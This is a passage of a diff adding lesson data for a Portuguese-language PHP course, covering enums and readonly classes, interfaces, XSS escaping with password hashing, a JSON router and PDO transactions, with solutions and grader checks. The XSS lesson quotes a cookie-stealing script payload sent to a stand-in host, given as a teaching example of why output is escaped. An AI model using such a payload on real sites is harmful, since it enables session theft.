+            "instructions": "Complete `aula-03-oop-enums.php` definindo `enum CourseLevel: string`, a `readonly class LessonSummary` com Constructor Property Promotion e método `label(): string`. Instancie usando `CourseLevel::from('avancado')` e tente mutar uma propriedade dentro de `try/catch (Error)` para provar a imutabilidade.",
+            "files": {
+              "filename": "aula-03-oop-enums.php",
+              "code": "<?php\ndeclare(strict_types=1);\n\n// TODO: definir enum CourseLevel: string com Beginner, Intermediate, Advanced\n\n// TODO: definir readonly class LessonSummary com Constructor Property Promotion\n\necho \"Implemente CourseLevel e LessonSummary\" . PHP_EOL;\n"
+            },
+            "solutionCode": "<?php\ndeclare(strict_types=1);\n\nenum CourseLevel: string\n{\n    case Beginner = 'iniciante';\n    case Intermediate = 'intermediario';\n    case Advanced = 'avancado';\n}\n\nfinal readonly class LessonSummary\n{\n    public function __construct(\n        public string $id,\n        public string $title,\n        public CourseLevel $level,\n        public int $minutes,\n    ) {}\n\n    public function label(): string\n    {\n        return \"{$this->id} | {$this->title} ({$this->level->value}, {$this->minutes}min)\";\n    }\n}\n\n$lesson = new LessonSummary('php-m2-01', 'OOP Moderna', CourseLevel::from('avancado'), 30);\necho $lesson->label() . PHP_EOL;\n\ntry {\n    // @phpstan-ignore-next-line\n    $lesson->minutes = 99;\n} catch (Error $e) {\n    echo \"Imutável: \" . $e->getMessage() . PHP_EOL;\n}\n",
+            "expectedConsoleOutput": [
+              "php-m2-01 | OOP Moderna (avancado, 30min)",
+              "Imutável: Cannot modify readonly property LessonSummary::$minutes"
+            ],
+            "checks": [
+              {
+                "id": "chk-backed-enum",
+                "description": "Define Backed Enum tipado como string",
+                "type": "code-regex",
+                "target": "enum\\s+CourseLevel\\s*:\\s*string"
+              },
+              {
+                "id": "chk-readonly-class",
+                "description": "Declara readonly class LessonSummary",
+                "type": "code-regex",
+                "target": "readonly\\s+class\\s+LessonSummary"
+              },
+              {
+                "id": "chk-enum-from",
+                "description": "Converte string externa via CourseLevel::from",
+                "type": "code-includes",
+                "target": "CourseLevel::from("
+              },
+              {
+                "id": "chk-catch-error-readonly",
+                "description": "Demonstra bloqueio de mutação capturando Error",
+                "type": "code-regex",
+                "target": "catch\\s*\\(\\s*Error\\s+\\$\\w+\\s*\\)"
+              }
+            ],
+            "localLab": {
+              "prerequisites": [
+                "PHP 8.3+"
+              ],
+              "quickCreatePowerShell": "@'\n<?php\ndeclare(strict_types=1);\nenum CourseLevel: string { case Beginner = 'iniciante'; case Intermediate = 'intermediario'; case Advanced = 'avancado'; }\nfinal readonly class LessonSummary {\n    public function __construct(public string $id, public string $title, public CourseLevel $level, public int $minutes) {}\n    public function label(): string { return \"{$this->id} | {$this->title} ({$this->level->value}, {$this->minutes}min)\"; }\n}\n$lesson = new LessonSummary('php-m2-01', 'OOP Moderna', CourseLevel::from('avancado'), 30);\necho $lesson->label() . PHP_EOL;\ntry { $lesson->minutes = 99; } catch (Error $e) { echo \"Imutável: \" . $e->getMessage() . PHP_EOL; }\n'@ | Set-Content -Path aula-03-oop-enums.php -Encoding UTF8; php aula-03-oop-enums.php",
+              "quickCreateBash": "cat << 'EOF' > aula-03-oop-enums.php\n<?php\ndeclare(strict_types=1);\nenum CourseLevel: string { case Beginner = 'iniciante'; case Intermediate = 'intermediario'; case Advanced = 'avancado'; }\nfinal readonly class LessonSummary {\n    public function __construct(public string $id, public string $title, public CourseLevel $level, public int $minutes) {}\n    public function label(): string { return \"{$this->id} | {$this->title} ({$this->level->value}, {$this->minutes}min)\"; }\n}\n$lesson = new LessonSummary('php-m2-01', 'OOP Moderna', CourseLevel::from('avancado'), 30);\necho $lesson->label() . PHP_EOL;\ntry { $lesson->minutes = 99; } catch (Error $e) { echo \"Imutável: \" . $e->getMessage() . PHP_EOL; }\nEOF\nphp aula-03-oop-enums.php",
+              "runCommand": "php aula-03-oop-enums.php",
+              "howToVerifyLocally": [
+                "Verifique que a primeira linha mostra `php-m2-01 | OOP Moderna (avancado, 30min)` e a segunda confirma o erro de `readonly property`."
+              ],
+              "troubleshooting": [
+                "Em projetos reais, classes `readonly` exigem PHP 8.2+. Para PHP 8.1, marque cada propriedade como `public readonly`."
+              ]
+            }
+          }
+        },
+        {
+          "id": "php-m2-02-interfaces-psr4",
+          "title": "Interfaces, Namespaces e Arquitetura Desacoplada (PSR-4)",
+          "level": "intermediario",
+          "estimatedMinutes": 30,
+          "objectives": [
+            "Organizar código com namespaces compatíveis com o padrão PSR-4 do Composer",
+            "Definir contratos via interface e aplicar Injeção de Dependência pelo construtor",
+            "Substituir implementações concretas sem alterar regras de negócio"
+          ],
+          "contentMarkdown": "## Composer, Autoloading PSR-4 e Inversão de Dependência\n\nEm projetos profissionais, nunca fazemos `require_once` manual para dezenas de classes. O **Composer** lê a seção `autoload.psr-4` do `composer.json` e carrega classes automaticamente conforme o namespace:\n\n```json\n{\n  \"autoload\": {\n    \"psr-4\": { \"Hubschool\\\\\": \"src/\" }\n  }\n}\n```\n\nAssim, a classe `Hubschool\\Notifications\\ConsoleNotifier` mora em `src/Notifications/ConsoleNotifier.php`.\n\n### Programando para Interfaces, não Implementações\n\nAo fazer o serviço `EnrollmentService` depender de `NotifierInterface` (em vez de `SmtpMailer` direto), você pode usar um notificador real em produção e um `ArrayNotifier` ou `ConsoleNotifier` nos testes sem alterar uma linha do serviço.",
+          "keyTakeaways": [
+            "PSR-4 mapeia prefixos de namespace diretamente para diretórios no disco.",
+            "Interfaces definem o contrato mínimo que o consumidor precisa.",
+            "Injeção de dependência via construtor com readonly facilita manutenção e testes unitários."
+          ],
+          "practice": {
+            "mode": "local-php",
+            "title": "Serviço Desacoplado com NotifierInterface e Namespace",
+            "instructions": "Complete `aula-04-interfaces.php` declarando `namespace Hubschool\\Domain;`, uma `interface NotifierInterface`, duas implementações (`ConsoleNotifier` e `MemoryNotifier`) e a classe `EnrollmentService` recebendo `private NotifierInterface $notifier` no construtor.",
+            "files": {
+              "filename": "aula-04-interfaces.php",
+              "code": "<?php\ndeclare(strict_types=1);\n\nnamespace Hubschool\\Domain;\n\n// TODO: definir interface NotifierInterface com método notify(string $recipient, string $message): void\n// TODO: implementar ConsoleNotifier e EnrollmentService usando injeção via construtor\n"
+            },
+            "solutionCode": "<?php\ndeclare(strict_types=1);\n\nnamespace Hubschool\\Domain;\n\ninterface NotifierInterface\n{\n    public function notify(string $recipient, string $message): void;\n}\n\nfinal class ConsoleNotifier implements NotifierInterface\n{\n    public function notify(string $recipient, string $message): void\n    {\n        echo \"[Console -> {$recipient}] {$message}\" . PHP_EOL;\n    }\n}\n\nfinal class MemoryNotifier implements NotifierInterface\n{\n    /** @var list<string> */\n    public array $sent = [];\n\n    public function notify(string $recipient, string $message): void\n    {\n        $this->sent[] = \"{$recipient}: {$message}\";\n    }\n}\n\nfinal readonly class EnrollmentService\n{\n    public function __construct(private NotifierInterface $notifier) {}\n\n    public function enroll(string $studentEmail, string $track): void\n    {\n        $this->notifier->notify($studentEmail, \"Matrícula confirmada em {$track}\");\n    }\n}\n\n$consoleService = new EnrollmentService(new ConsoleNotifier());\n$consoleService->enroll('ana@hubschool.local', 'PHP 8.5');\n\n$memory = new MemoryNotifier();\n$testService = new EnrollmentService($memory);\n$testService->enroll('bia@hubschool.local', 'Node.js 26');\necho \"Registradas em memória: \" . count($memory->sent) . PHP_EOL;\n",
+            "expectedConsoleOutput": [
+              "[Console -> ana@hubschool.local] Matrícula confirmada em PHP 8.5",
+              "Registradas em memória: 1"
+            ],
+            "checks": [
+              {
+                "id": "chk-namespace",
+                "description": "Declara namespace Hubschool\\Domain",
+                "type": "code-includes",
+                "target": "namespace Hubschool\\Domain;"
+              },
+              {
+                "id": "chk-interface-def",
+                "description": "Define interface NotifierInterface",
+                "type": "code-includes",
+                "target": "interface NotifierInterface"
+              },
+              {
+                "id": "chk-implements",
+                "description": "Implementa NotifierInterface em classe concreta",
+                "type": "code-regex",
+                "target": "implements\\s+NotifierInterface"
+              },
+              {
+                "id": "chk-di-constructor",
+                "description": "Injeta NotifierInterface no construtor de EnrollmentService",
+                "type": "code-includes",
+                "target": "private NotifierInterface $notifier"
+              }
+            ],
+            "localLab": {
+              "prerequisites": [
+                "PHP 8.3+"
+              ],
+              "quickCreatePowerShell": "@'\n<?php\ndeclare(strict_types=1);\nnamespace Hubschool\\Domain;\ninterface NotifierInterface { public function notify(string $recipient, string $message): void; }\nfinal class ConsoleNotifier implements NotifierInterface { public function notify(string $recipient, string $message): void { echo \"[Console -> {$recipient}] {$message}\" . PHP_EOL; } }\nfinal class MemoryNotifier implements NotifierInterface { public array $sent = []; public function notify(string $recipient, string $message): void { $this->sent[] = \"{$recipient}: {$message}\"; } }\nfinal readonly class EnrollmentService {\n    public function __construct(private NotifierInterface $notifier) {}\n    public function enroll(string $studentEmail, string $track): void { $this->notifier->notify($studentEmail, \"Matrícula confirmada em {$track}\"); }\n}\n(new EnrollmentService(new ConsoleNotifier()))->enroll('ana@hubschool.local', 'PHP 8.5');\n$mem = new MemoryNotifier(); (new EnrollmentService($mem))->enroll('bia@hubschool.local', 'Node.js 26');\necho \"Registradas em memória: \" . count($mem->sent) . PHP_EOL;\n'@ | Set-Content -Path aula-04-interfaces.php -Encoding UTF8; php aula-04-interfaces.php",
+              "quickCreateBash": "cat << 'EOF' > aula-04-interfaces.php\n<?php\ndeclare(strict_types=1);\nnamespace Hubschool\\Domain;\ninterface NotifierInterface { public function notify(string $recipient, string $message): void; }\nfinal class ConsoleNotifier implements NotifierInterface { public function notify(string $recipient, string $message): void { echo \"[Console -> {$recipient}] {$message}\" . PHP_EOL; } }\nfinal class MemoryNotifier implements NotifierInterface { public array $sent = []; public function notify(string $recipient, string $message): void { $this->sent[] = \"{$recipient}: {$message}\"; } }\nfinal readonly class EnrollmentService {\n    public function __construct(private NotifierInterface $notifier) {}\n    public function enroll(string $studentEmail, string $track): void { $this->notifier->notify($studentEmail, \"Matrícula confirmada em {$track}\"); }\n}\n(new EnrollmentService(new ConsoleNotifier()))->enroll('ana@hubschool.local', 'PHP 8.5');\n$mem = new MemoryNotifier(); (new EnrollmentService($mem))->enroll('bia@hubschool.local', 'Node.js 26');\necho \"Registradas em memória: \" . count($mem->sent) . PHP_EOL;\nEOF\nphp aula-04-interfaces.php",
+              "runCommand": "php aula-04-interfaces.php",
+              "howToVerifyLocally": [
+                "Confirme as duas saídas: notificação no console e contagem `Registradas em memória: 1`."
+              ],
+              "troubleshooting": [
+                "Em um arquivo único de laboratório todas as classes compartilham o mesmo `namespace` no topo; com Composer PSR-4, cada classe vai para seu próprio arquivo."
+              ]
+            }
+          }
+        }
+      ]
+    },
+    {
+      "id": "php-m3",
+      "title": "Web Segura: APIs JSON, Sessões, Hash & Anti-XSS",
+      "level": "intermediario",
+      "description": "Construa endpoints HTTP para o servidor embutido php -S, sanitize saídas contra XSS e proteja credenciais com password_hash.",
+      "lessons": [
+        {
+          "id": "php-m3-01-xss-password-hash",
+          "title": "Proteção Anti-XSS (htmlspecialchars) e Senhas com password_hash",
+          "level": "intermediario",
+          "estimatedMinutes": 30,
+          "objectives": [
+            "Neutralizar payloads XSS usando htmlspecialchars com ENT_QUOTES | ENT_SUBSTITUTE e UTF-8",
+            "Gerar hashes seguros de senha com password_hash(..., PASSWORD_DEFAULT)",
+            "Validar login usando password_verify sem expor senhas em texto plano"
+          ],
+          "contentMarkdown": "## Segurança Essencial em Aplicações Web PHP\n\n### 1. Nunca confie em dados enviados pelo usuário no HTML (Anti-XSS)\n\nSe um formulário grava `<script>fetch(\"https://evil.test?c=\"+document.cookie)</script>` no nome de perfil e o servidor imprime `echo $name;`, qualquer visitante executará o script no navegador. Use sempre:\n\n```php\nfunction escapeHtml(string $value): string\n{\n    return htmlspecialchars($value, ENT_QUOTES | ENT_SUBSTITUTE, 'UTF-8');\n}\n```\n\nA flag **`ENT_QUOTES`** garante que tanto aspas duplas quanto simples sejam convertidas (`&quot;` e `&#039;`), protegendo inclusive atributos HTML como `<input value=\"...\">`.\n\n### 2. Armazenamento de Senhas com `password_hash`\n\nNunca use `md5()`, `sha1()` ou `hash('sha256', ...)` para senhas. A função nativa **`password_hash($plain, PASSWORD_DEFAULT)`** utiliza algoritmo adaptativo resistente a GPU (atualmente bcrypt/argon2), gera **salt criptográfico único** por usuário e embute o algoritmo/custo no próprio hash retornado — permitindo que **`password_verify($plain, $hash)`** valide corretamente mesmo quando o algoritmo padrão evoluir no futuro.",
+          "keyTakeaways": [
+            "Use htmlspecialchars($v, ENT_QUOTES | ENT_SUBSTITUTE, \"UTF-8\") em toda saída HTML dinâmica.",
+            "password_hash(..., PASSWORD_DEFAULT) gera salt aleatório automático em cada chamada.",
+            "password_verify() realiza comparação em tempo constante contra ataques de temporização."
+          ],
+          "practice": {
+            "mode": "local-php",
+            "title": "Sanitizador Anti-XSS e Cofre de Senhas",
+            "instructions": "Complete `aula-05-seguranca.php` implementando `escapeHtml(string $value): string` com `htmlspecialchars(..., ENT_QUOTES | ENT_SUBSTITUTE, 'UTF-8')` e `verifyCredentials(...)` com `password_hash` e `password_verify`. Teste um payload `<script>alert(1)</script>` e duas verificações de senha (correta e incorreta).",
+            "files": {
+              "filename": "aula-05-seguranca.php",
+              "code": "<?php\ndeclare(strict_types=1);\n\nfunction escapeHtml(string $value): string\n{\n    // TODO: aplicar htmlspecialchars com ENT_QUOTES | ENT_SUBSTITUTE e UTF-8\n    return $value;\n}\n\n// TODO: gerar hash com password_hash(..., PASSWORD_DEFAULT) e testar password_verify\n"
+            },
+            "solutionCode": "<?php\ndeclare(strict_types=1);\n\nfunction escapeHtml(string $value): string\n{\n    return htmlspecialchars($value, ENT_QUOTES | ENT_SUBSTITUTE, 'UTF-8');\n}\n\n$xssPayload = '<script>alert(\"xss\")</script>';\necho \"HTML seguro: \" . escapeHtml($xssPayload) . PHP_EOL;\n\n$plain = 'Hubschool#2026!';\n$hash = password_hash($plain, PASSWORD_DEFAULT);\necho \"Senha correta: \" . (password_verify($plain, $hash) ? 'OK' : 'FALHA') . PHP_EOL;\necho \"Senha errada: \" . (password_verify('123456', $hash) ? 'OK' : 'BLOQUEADA') . PHP_EOL;\n",
+            "expectedConsoleOutput": [
+              "HTML seguro: &lt;script&gt;alert(&quot;xss&quot;)&lt;/script&gt;",
+              "Senha correta: OK",
+              "Senha errada: BLOQUEADA"
+            ],
+            "checks": [
+              {
+                "id": "chk-htmlspecialchars",
+                "description": "Usa htmlspecialchars com ENT_QUOTES e UTF-8",
+                "type": "code-regex",
+                "target": "htmlspecialchars\\([^)]*ENT_QUOTES[^)]*UTF-8"
+              },
+              {
+                "id": "chk-password-hash",
+                "description": "Usa password_hash com PASSWORD_DEFAULT",
+                "type": "code-regex",
+                "target": "password_hash\\([^)]*PASSWORD_DEFAULT"
+              },
+              {
+                "id": "chk-password-verify",
+                "description": "Valida senha utilizando password_verify",
+                "type": "code-includes",
+                "target": "password_verify("
+              }
+            ],
+            "localLab": {
+              "prerequisites": [
+                "PHP 8.3+"
+              ],
+              "quickCreatePowerShell": "@'\n<?php\ndeclare(strict_types=1);\nfunction escapeHtml(string $value): string { return htmlspecialchars($value, ENT_QUOTES | ENT_SUBSTITUTE, 'UTF-8'); }\n$xssPayload = '<script>alert(\"xss\")</script>';\necho \"HTML seguro: \" . escapeHtml($xssPayload) . PHP_EOL;\n$plain = 'Hubschool#2026!';\n$hash = password_hash($plain, PASSWORD_DEFAULT);\necho \"Senha correta: \" . (password_verify($plain, $hash) ? 'OK' : 'FALHA') . PHP_EOL;\necho \"Senha errada: \" . (password_verify('123456', $hash) ? 'OK' : 'BLOQUEADA') . PHP_EOL;\n'@ | Set-Content -Path aula-05-seguranca.php -Encoding UTF8; php aula-05-seguranca.php",
+              "quickCreateBash": "cat << 'EOF' > aula-05-seguranca.php\n<?php\ndeclare(strict_types=1);\nfunction escapeHtml(string $value): string { return htmlspecialchars($value, ENT_QUOTES | ENT_SUBSTITUTE, 'UTF-8'); }\n$xssPayload = '<script>alert(\"xss\")</script>';\necho \"HTML seguro: \" . escapeHtml($xssPayload) . PHP_EOL;\n$plain = 'Hubschool#2026!';\n$hash = password_hash($plain, PASSWORD_DEFAULT);\necho \"Senha correta: \" . (password_verify($plain, $hash) ? 'OK' : 'FALHA') . PHP_EOL;\necho \"Senha errada: \" . (password_verify('123456', $hash) ? 'OK' : 'BLOQUEADA') . PHP_EOL;\nEOF\nphp aula-05-seguranca.php",
+              "runCommand": "php aula-05-seguranca.php",
+              "howToVerifyLocally": [
+                "Confirme que `<script>` foi escapado para `&lt;script&gt;` e que apenas a senha exata retornou `OK`."
+              ],
+              "troubleshooting": [
+                "Para sessões web reais, lembre também de configurar `session_set_cookie_params(['httponly' => true, 'samesite' => 'Lax'])` antes de `session_start()`."
+              ]
+            }
+          }
+        },
+        {
+          "id": "php-m3-02-api-json-http",
+          "title": "Roteamento HTTP com php -S, Superglobais e API JSON Segura",
+          "level": "intermediario",
+          "estimatedMinutes": 35,
+          "objectives": [
+            "Extrair método e caminho com $_SERVER['REQUEST_METHOD'] e parse_url($_SERVER['REQUEST_URI'], PHP_URL_PATH)",
+            "Ler payloads JSON enviados em POST via file_get_contents('php://input')",
+            "Emitir respostas JSON com http_response_code e header Content-Type + X-Content-Type-Options"
+          ],
+          "contentMarkdown": "## Escrevendo uma API JSON Pura (e Testável no CLI)\n\nQuando o PHP responde a uma requisição via **`php -S 127.0.0.1:8000 aula-06-api-json.php`** (ou PHP-FPM), os dados da requisição vêm nas superglobais **`$_SERVER`** e no stream **`php://input`** (para corpos JSON, já que `$_POST` só preenche `application/x-www-form-urlencoded` ou `multipart/form-data`).\n\n### Separando Roteamento Puro da SAPI Web\n\nUma excelente prática arquitetural é encapsular a lógica em uma função pura `handleRequest(string $method, string $path, string $rawBody): array` retornando `[$status, $payload]`. Assim:\n\n- Quando `PHP_SAPI !== 'cli'` (rodando em `php -S` ou FPM), o script lê `$_SERVER` e `php://input`, chama `http_response_code($status)` e `header(...)`.\n- Quando `PHP_SAPI === 'cli'`, podemos testar todas as rotas instantaneamente no terminal sem subir servidor!",
+          "keyTakeaways": [
+            "Corpos JSON no PHP são lidos via file_get_contents(\"php://input\"), não em $_POST.",
+            "Use parse_url($uri, PHP_URL_PATH) para ignorar query strings na correspondência de rotas.",
+            "Verificar PHP_SAPI !== \"cli\" permite reutilizar o mesmo roteador tanto em php -S quanto em testes CLI."
+          ],
+          "practice": {
+            "mode": "local-php",
+            "title": "Mini Roteador REST Dual (CLI + php -S)",
+            "instructions": "Complete `aula-06-api-json.php` implementando `handleRequest(string $method, string $path, string $rawBody): array` para `GET /health` (`200`), `POST /api/echo` com `json_decode(..., true, 512, JSON_THROW_ON_ERROR)` (`201` ou `400` se inválido) e `404` padrão. Conecte `PHP_SAPI !== 'cli'` usando `$_SERVER`, `php://input`, `http_response_code` e `header`.",
+            "files": {
+              "filename": "aula-06-api-json.php",
+              "code": "<?php\ndeclare(strict_types=1);\n\nfunction handleRequest(string $method, string $path, string $rawBody = ''): array\n{\n    // TODO: implementar GET /health, POST /api/echo (com JSON_THROW_ON_ERROR) e 404\n    return [404, ['error' => 'Not found']];\n}\n\nif (PHP_SAPI === 'cli') {\n    // TODO: simular chamadas GET /health, POST /api/echo válido e POST inválido\n}\n"
+            },
+            "solutionCode": "<?php\ndeclare(strict_types=1);\n\nfunction handleRequest(string $method, string $path, string $rawBody = ''): array\n{\n    if ($method === 'GET' && $path === '/health') {\n        return [200, ['status' => 'ok', 'runtime' => PHP_VERSION]];\n    }\n    if ($method === 'POST' && $path === '/api/echo') {\n        try {\n            $data = json_decode($rawBody, true, 512, JSON_THROW_ON_ERROR);\n            return [201, ['received' => $data]];\n        } catch (JsonException) {\n            return [400, ['error' => 'JSON inválido']];\n        }\n    }\n    return [404, ['error' => 'Rota não encontrada']];\n}\n\nif (PHP_SAPI !== 'cli') {\n    $method = $_SERVER['REQUEST_METHOD'] ?? 'GET';\n    $path = parse_url($_SERVER['REQUEST_URI'] ?? '/', PHP_URL_PATH) ?: '/';\n    $rawBody = file_get_contents('php://input') ?: '';\n    [$status, $payload] = handleRequest($method, $path, $rawBody);\n    http_response_code($status);\n    header('Content-Type: application/json; charset=utf-8');\n    header('X-Content-Type-Options: nosniff');\n    echo json_encode($payload, JSON_THROW_ON_ERROR | JSON_UNESCAPED_UNICODE);\n    return;\n}\n\nforeach ([\n    ['GET', '/health', ''],\n    ['POST', '/api/echo', '{\"msg\":\"ola\"}'],\n    ['POST', '/api/echo', '{invalido'],\n] as [$m, $p, $b]) {\n    [$st, $res] = handleRequest($m, $p, $b);\n    echo \"{$m} {$p} -> {$st} \" . json_encode($res, JSON_UNESCAPED_UNICODE) . PHP_EOL;\n}\n",
+            "expectedConsoleOutput": [
+              "GET /health -> 200 {\"status\":\"ok\",\"runtime\":\"8.5.11\"}",
+              "POST /api/echo -> 201 {\"received\":{\"msg\":\"ola\"}}",
+              "POST /api/echo -> 400 {\"error\":\"JSON inválido\"}"
+            ],
+            "checks": [
+              {
+                "id": "chk-json-exception",
+                "description": "Captura JsonException ao decodificar corpo JSON",
+                "type": "code-includes",
+                "target": "catch (JsonException"
+              },
+              {
+                "id": "chk-php-input",
+                "description": "Lê corpo bruto via file_get_contents('php://input')",
+                "type": "code-includes",
+                "target": "php://input"
+              },
+              {
+                "id": "chk-parse-url",
+                "description": "Extrai pathname com parse_url(..., PHP_URL_PATH)",
+                "type": "code-includes",
+                "target": "PHP_URL_PATH"
+              },
+              {
+                "id": "chk-http-response-code",
+                "description": "Define status HTTP via http_response_code e header JSON",
+                "type": "code-regex",
+                "target": "http_response_code\\([\\s\\S]*header\\('Content-Type: application/json"
+              }
+            ],
+            "localLab": {
+              "prerequisites": [
+                "PHP 8.3+"
+              ],
+              "quickCreatePowerShell": "@'\n<?php\ndeclare(strict_types=1);\nfunction handleRequest(string $method, string $path, string $rawBody = ''): array {\n    if ($method === 'GET' && $path === '/health') return [200, ['status' => 'ok', 'runtime' => PHP_VERSION]];\n    if ($method === 'POST' && $path === '/api/echo') {\n        try { return [201, ['received' => json_decode($rawBody, true, 512, JSON_THROW_ON_ERROR)]]; } catch (JsonException) { return [400, ['error' => 'JSON inválido']]; }\n    }\n    return [404, ['error' => 'Rota não encontrada']];\n}\nif (PHP_SAPI !== 'cli') {\n    [$st, $p] = handleRequest($_SERVER['REQUEST_METHOD'] ?? 'GET', parse_url($_SERVER['REQUEST_URI'] ?? '/', PHP_URL_PATH) ?: '/', file_get_contents('php://input') ?: '');\n    http_response_code($st); header('Content-Type: application/json; charset=utf-8'); header('X-Content-Type-Options: nosniff');\n    echo json_encode($p, JSON_THROW_ON_ERROR | JSON_UNESCAPED_UNICODE); return;\n}\nforeach ([['GET', '/health', ''], ['POST', '/api/echo', '{\"msg\":\"ola\"}'], ['POST', '/api/echo', '{invalido']] as [$m, $p, $b]) {\n    [$st, $res] = handleRequest($m, $p, $b);\n    echo \"{$m} {$p} -> {$st} \" . json_encode($res, JSON_UNESCAPED_UNICODE) . PHP_EOL;\n}\n'@ | Set-Content -Path aula-06-api-json.php -Encoding UTF8; php aula-06-api-json.php",
+              "quickCreateBash": "cat << 'EOF' > aula-06-api-json.php\n<?php\ndeclare(strict_types=1);\nfunction handleRequest(string $method, string $path, string $rawBody = ''): array {\n    if ($method === 'GET' && $path === '/health') return [200, ['status' => 'ok', 'runtime' => PHP_VERSION]];\n    if ($method === 'POST' && $path === '/api/echo') {\n        try { return [201, ['received' => json_decode($rawBody, true, 512, JSON_THROW_ON_ERROR)]]; } catch (JsonException) { return [400, ['error' => 'JSON inválido']]; }\n    }\n    return [404, ['error' => 'Rota não encontrada']];\n}\nif (PHP_SAPI !== 'cli') {\n    [$st, $p] = handleRequest($_SERVER['REQUEST_METHOD'] ?? 'GET', parse_url($_SERVER['REQUEST_URI'] ?? '/', PHP_URL_PATH) ?: '/', file_get_contents('php://input') ?: '');\n    http_response_code($st); header('Content-Type: application/json; charset=utf-8'); header('X-Content-Type-Options: nosniff');\n    echo json_encode($p, JSON_THROW_ON_ERROR | JSON_UNESCAPED_UNICODE); return;\n}\nforeach ([['GET', '/health', ''], ['POST', '/api/echo', '{\"msg\":\"ola\"}'], ['POST', '/api/echo', '{invalido']] as [$m, $p, $b]) {\n    [$st, $res] = handleRequest($m, $p, $b);\n    echo \"{$m} {$p} -> {$st} \" . json_encode($res, JSON_UNESCAPED_UNICODE) . PHP_EOL;\n}\nEOF\nphp aula-06-api-json.php",
+              "runCommand": "php aula-06-api-json.php",
+              "howToVerifyLocally": [
+                "Rode `php aula-06-api-json.php` para validar as 3 rotas no CLI.",
+                "Opcionalmente, suba o servidor real com `php -S 127.0.0.1:8000 aula-06-api-json.php` e acesse `http://127.0.0.1:8000/health`."
+              ],
+              "troubleshooting": [
+                "No Windows, certifique-se de que nenhum outro serviço esteja usando a porta 8000 antes de rodar `php -S`."
+              ]
+            }
+          }
+        }
+      ]
+    },
+    {
+      "id": "php-m4",
+      "title": "Persistência PDO SQLite, Transações & Testes",
+      "level": "avancado",
+      "description": "Garanta integridade de dados com PDO SQLite, Prepared Statements, transações atômicas (commit/rollBack) e testes automatizados de domínio.",
+      "lessons": [
+        {
+          "id": "php-m4-01-pdo-sqlite-transacoes",
+          "title": "PDO SQLite, Prepared Statements e Transações Atômicas",
+          "level": "avancado",
+          "estimatedMinutes": 35,
+          "objectives": [
+            "Configurar PDO SQLite com ERRMODE_EXCEPTION e FETCH_ASSOC",
+            "Proteger queries contra SQL Injection com prepare() e execute()",
+            "Executar operações financeiras/críticas dentro de beginTransaction / commit / rollBack"
+          ],
+          "contentMarkdown": "## Atomicidade e Segurança com PDO\n\nO **PDO (PHP Data Objects)** fornece uma interface consistente para SQLite, PostgreSQL e MySQL. Ao instanciar `new PDO('sqlite::memory:', ...)`, sempre configure:\n\n- **`PDO::ATTR_ERRMODE => PDO::ERRMODE_EXCEPTION`**: converte qualquer falha SQL em `PDOException`.\n- **`PDO::ATTR_DEFAULT_FETCH_MODE => PDO::FETCH_ASSOC`**: evita duplicação de chaves numéricas e associativas.\n\n### Transações Atômicas (Tudo ou Nada)\n\nAo transferir créditos entre duas carteiras (debitar origem e creditar destino), uma falha entre os dois comandos deixaria o banco inconsistente. Envolver os dois `UPDATE`s em **`$pdo->beginTransaction()`**, **`$pdo->commit()`** e **`$pdo->rollBack()`** no `catch (Throwable $e)` garante atomicidade absoluta.",
+          "keyTakeaways": [
+            "Sempre configure PDO::ERRMODE_EXCEPTION na construção do PDO.",
+            "Transações garantem que ou todas as queries gravam juntas (commit) ou nenhuma altera o banco (rollBack).",
+            "Prepared statements com placeholders (? ou :nome) eliminam SQL Injection."
+          ],
+          "practice": {
+            "mode": "local-php",
+            "title": "Transferência Atômica em PDO SQLite com Rollback",
+            "instructions": "Complete `aula-07-pdo-sqlite.php` criando uma conexão `new PDO('sqlite::memory:', ...)` com `ERRMODE_EXCEPTION`, tabela `wallets`, função `transfer(PDO $pdo, string $from, string $to, int $amount)` usando `beginTransaction()`, `prepare()`/`execute()`, `commit()` e `rollBack()` quando o saldo for insuficiente.",
+            "files": {
+              "filename": "aula-07-pdo-sqlite.php",
+              "code": "<?php\ndeclare(strict_types=1);\n\n// TODO: conectar PDO sqlite::memory: com ERRMODE_EXCEPTION\n// TODO: criar tabela wallets, inserir Ana (100) e Bruno (50)\n// TODO: implementar transfer() com beginTransaction, commit e rollBack\n"
+            },
+            "solutionCode": "<?php\ndeclare(strict_types=1);\n\n$pdo = new PDO('sqlite::memory:', null, null, [\n    PDO::ATTR_ERRMODE => PDO::ERRMODE_EXCEPTION,\n    PDO::ATTR_DEFAULT_FETCH_MODE => PDO::FETCH_ASSOC,\n]);\n\n$pdo->exec('CREATE TABLE wallets (owner TEXT PRIMARY KEY, balance INTEGER NOT NULL)');\n$seed = $pdo->prepare('INSERT INTO wallets (owner, balance) VALUES (?, ?)');\n$seed->execute(['Ana', 100]);\n$seed->execute(['Bruno', 50]);\n\nfunction transfer(PDO $pdo, string $from, string $to, int $amount): void\n{\n    $pdo->beginTransaction();\n    try {\n        $check = $pdo->prepare('SELECT balance FROM wallets WHERE owner = ?');\n        $check->execute([$from]);\n        $row = $check->fetch();\n        if (!$row || (int) $row['balance'] < $amount) {\n            throw new RuntimeException('Saldo insuficiente');\n        }\n        $pdo->prepare('UPDATE wallets SET balance = balance - ? WHERE owner = ?')->execute([$amount, $from]);\n        $pdo->prepare('UPDATE wallets SET balance = balance + ? WHERE owner = ?')->execute([$amount, $to]);\n        $pdo->commit();\n    } catch (Throwable $e) {\n        if ($pdo->inTransaction()) {\n            $pdo->rollBack();\n        }\n        throw $e;\n    }\n}\n\ntransfer($pdo, 'Ana', 'Bruno', 40);\ntry {\n    transfer($pdo, 'Ana', 'Bruno', 999);\n} catch (RuntimeException $e) {\n    echo \"Rollback OK: \" . $e->getMessage() . PHP_EOL;\n}\n\n$balances = $pdo->query('SELECT owner, balance FROM wallets ORDER BY owner')->fetchAll();\necho json_encode($balances) . PHP_EOL;\n",
+            "expectedConsoleOutput": [
+              "Rollback OK: Saldo insuficiente",
+              "[{\"owner\":\"Ana\",\"balance\":60},{\"owner\":\"Bruno\",\"balance\":90}]"
+            ],
+            "checks": [
+              {
+                "id": "chk-new-pdo-sqlite",
+                "description": "Abre conexão PDO SQLite em memória",
+                "type": "code-includes",
+                "target": "new PDO('sqlite::memory:'"
+              },
+              {
+                "id": "chk-errmode-exception",
+                "description": "Configura PDO::ERRMODE_EXCEPTION",
+                "type": "code-includes",
+                "target": "PDO::ERRMODE_EXCEPTION"
+              },
+              {
+                "id": "chk-transaction-lifecycle",
+                "description": "Controla atomicidade com beginTransaction, commit e rollBack",
+                "type": "code-regex",
